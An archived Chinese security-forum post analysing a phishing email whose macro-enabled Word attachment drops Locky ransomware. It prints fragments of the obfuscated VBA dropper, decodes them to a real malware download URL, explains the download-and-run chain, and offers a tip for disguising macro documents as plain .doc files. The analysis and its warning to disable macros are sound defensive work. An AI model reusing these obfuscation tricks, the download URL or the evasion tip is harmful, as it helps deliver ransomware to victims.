@@ -1,0 +1,198 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>警惕勒索软件，别乱打开office文档</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>警惕勒索软件，别乱打开office文档</h1>
+
+<div class="meta">
+
+作者：Twi1ight
+
+<br>
+
+发布时间：2016-05-05 17:39:04
+
+<br>
+
+浏览：6186
+
+&nbsp;&nbsp;
+
+评论：25
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">警惕勒索软件，别乱打开office文档</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2016-05-05 17:39:04</span>
+<span class="meta_comments"><a href="articles-33938.html#comments">25</a></span>
+                        <span class="meta_author"><a href="members-profile-5997.html" title="Twi1ight" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Twi1ight</a></span>
+                        <span class="meta_eyes">6186</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">前两天公司邮箱突然收到一封鸟语邮件，一开始以为是普通广告垃圾邮件，后来一看还带着<font color="Red">docm</font>的附件，就知道这肯定是钓鱼邮件，今天正好有时间分析一下<br>
+<br>
+邮件内容如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1605/1605051645998b895e423fa46d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1605/1605051645998b895e423fa46d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+把这些鸟语放到在线翻译上检测了下，翻译成中文是这样的：<br>
+<div class="quote"><blockquote>你好，<br>
+讨论的最后两个附上发票，请解决<br>
+亲切的问候，<br>
+他avdyl</blockquote></div><br>
+
+<br>
+把附件下载下来，用oledump分析下具体信息：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1605/1605051657b09c7e79efa9959f.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1605/1605051657b09c7e79efa9959f.png" class="size-full visible animated" width="440px"></a></div><br>
+可以看到A11到A15几个段都是宏，用oledump依次提取这些宏<br>
+<br>
+首先看A14段的ThisDocument，office宏一般会设置为自动运行，这就需要配合一个函数autoopen，类似C语言中的main，这个函数都是在ThisDocument中定义的，找到这个函数一路分析下去就能知道这个宏木马在干啥<div id="code0"><pre><code class="vb">Sub autoopen()<br>
+If deletemonsters(0) &gt; 0 Then<br>
+&nbsp;&nbsp;makeplatform 0, 0, 0, 0<br>
+End If<br>
+End Sub</code></pre></div>autoopen先调用了deletemonsters，然后返回值大于0就继续调用makeplatform，我一开始还全部函数都跟着看，后来发现很多是无用代码，都是用来混淆和免杀的，加入一些正常代码能减少被杀软认出来的可能<br>
+<br>
+然后来到一个这样的代码段<div id="code1"><pre><code class="vb">Public Function KARASIK77(vData As Variant, tipo As String, Optional EsNulo As String) As Variant<br>
+&nbsp; &nbsp; Dim Cad As String<br>
+&nbsp; &nbsp; Dim ValorNumericoCero As Boolean<br>
+&nbsp; &nbsp; KARASIK771<br>
+&nbsp; &nbsp; Dim aKARASIK As String<br>
+<br>
+&nbsp; &nbsp; aKARASIK = KARASIK_Gudvin(UserForm2.Image1.ControlTipText, "00", "e")<br>
+&nbsp; &nbsp; aKARASIK = KARASIK_Gudvin(aKARASIK, "D!", "M")<br>
+&nbsp; &nbsp; aKARASIK = KARASIK_Gudvin(aKARASIK, "bri", "s")<br>
+&nbsp; &nbsp; KARASIK__57 = Split(aKARASIK, "10)")<br>
+&nbsp; &nbsp; KARASIKSPL = Split("1664\r\n1856\r\n1856\r\n1792\r\n928\r\n752\r\n752\r\n1552\r\n1792\r\n1856\r\n1616\r\n1712\r\n1552\r\n800\r\n832\r\n736\r\n1840\r\n1856\r\n1824\r\n1616\r\n1632\r\n1552\r\n736\r\n1792\r\n1728\r\n752\r\n896\r\n912\r\n1936\r\n1648\r\n880\r\n1648\r\n896\r\n880\r\n1568\r\n1936\r\n1680", "\r\n")<br>
+&nbsp; &nbsp; Set KARASIK__1 = CreateObject(KARASIK__57(0)) 'Microsoft.XMLHTTP'<br>
+&nbsp; &nbsp; GetArgs "", ""</code></pre></div>看这里KARASIK_Gudvin是Replace函数的包装，最后KARASIK__57是一个数组，这全部数据的来源是UserForm2.Image1.ControlTipText，是一个表单控件的提示信息，这个字符串存放的位置真是选的不错<br>
+继续用oledump去提取UserForm2这个表单的信息，然后在A5提取到了这个字符串<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1605/16050517102689db2725eefba3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1605/16050517102689db2725eefba3.png" class="size-full visible animated" width="480px"></a></div><br>
+<div id="code4"><pre><code>D!icrobrioft.XD!LHTTP10)Adodb.britr00aD!10)brih00ll.Application10)Wbricript.brih00ll10)Proc00bribri10)G00T10)T00D!P10)Typ0010)op00n10)writ0010)r00briponbri00Body10)briav00tofil0010)\kristi00n.00x00</code></pre></div><br>
+用python处理下结果，可以看到是一些危险的vbs关键字<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1605/1605051717bc21be6b40afc2b3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1605/1605051717bc21be6b40afc2b3.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+然后是那串很长的KARASIKSPL = Split("1664\r\n1856\r\n，往下找到相关代码<div id="code2"><pre><code class="vb">&nbsp; &nbsp; For KARASIK__8 = LBound(KARASIKSPL) To UBound(KARASIKSPL)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;IS_3_KARASIK = IS_3_KARASIK &amp; Chr(CInt(KARASIKSPL(KARASIK__8)) / 16)<br>
+&nbsp; &nbsp; Next KARASIK__8</code></pre></div>同样python处理后：<div id="code3"><pre><code class="py">In[63]: t = '1664\r\n1856\r\n1856\r\n1792\r\n928\r\n752\r\n752\r\n1552\r\n1792\r\n1856\r\n1616\r\n1712\r\n1552\r\n800\r\n832\r\n736\r\n1840\r\n1856\r\n1824\r\n1616\r\n1632\r\n1552\r\n736\r\n1792\r\n1728\r\n752\r\n896\r\n912\r\n1936\r\n1648\r\n880\r\n1648\r\n896\r\n880\r\n1568\r\n1936\r\n1680'<br>
+In[64]: ''.join(map(chr, map(lambda x: int(x)/16, t.split('\r\n'))))<br>
+Out[64]: 'http://apteka24.strefa.pl/89yg7g87byi'</code></pre></div>是一个下载地址<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fapteka24.strefa.pl%2F89yg7g87byi" target="_blank">http://apteka24.strefa.pl/89yg7g87byi</a><br>
+<br>
+往后跟就是使用Microsoft.XMLHTTP创建对象，下载url中的文件，用Adodb.streaM的savetofile方法写入Temp目录，然后调用shell.Application运行改exe<br>
+<br>
+然后我尝试去下载这个url时已经下不到了，Google搜索了下发现最近89yg7g87byi这个文件名到处都是，估计有人在大批量的发送钓鱼邮件<br>
+找了好几个url后终于下载到了这个文件，放到虚拟机里用peid查了下，查不到信息，然后准备用od载入看看<br>
+<br>
+结果一不小心点到F9跑起来了，然后等了一会就看到了这个<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1605/1605051724a117e7432ddc029d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1605/1605051724a117e7432ddc029d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+原来是个勒索软件，o(╯□╰)o，虚拟机里的文档类的文件全部被加密成了27818F44D40C57E9E4609D7CEA83BE64.locky这种样子<br>
+<br>
+没想到现在这种勒索软件已经猖狂到这种地步了，不懂我公司的邮箱是怎么泄露出去，还有这种邮件居然绕过了公司的邮件安全网关，分析了下他的免杀方案其实做的挺不错的，很多正常代码中夹着恶意代码<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1605/16050517349da224ca620010f1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1605/16050517349da224ca620010f1.png" class="size-full visible animated" width="480px"></a></div><br>
+像这种函数定义方式，恶意代码运行完后直接加了句Exit Function，后面红框中的代码完全是没用的正常代码，乍看之下还以为这个函数真的是处理数据库相关的。<br>
+<br>
+另外设计邮件的人还挺懂中国国情的，连发票都知道。<br>
+不过也有可以改进的地方，比如附件名的后缀，office2013以后带宏的文档后缀必须要改成docm，不带宏的是docx，这里稍微注意点就能看出来问题了，解决办法是保存为2003-2007格式的，那样既可以带宏，后缀又是doc（我好像说太多了，你们别干坏事）<br>
+总之平常得多注意这类邮件或者文件，最好完全关闭office的宏<br>
+<br>
+自评TCV：0</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/97_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5997.html"><span class="gif_rain" style="color: #FF0478; text-shadow: 2px 2px 5px #007CFF; font-weight: 800;">Twi1ight</span></a><span class="posts">41篇文章</span><span class="posts">1644篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><a href="http://twi1ight.com" target="_blank">昊天金阙无上至尊自然妙有弥罗至真玉皇大天尊玄穹高上帝</a></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
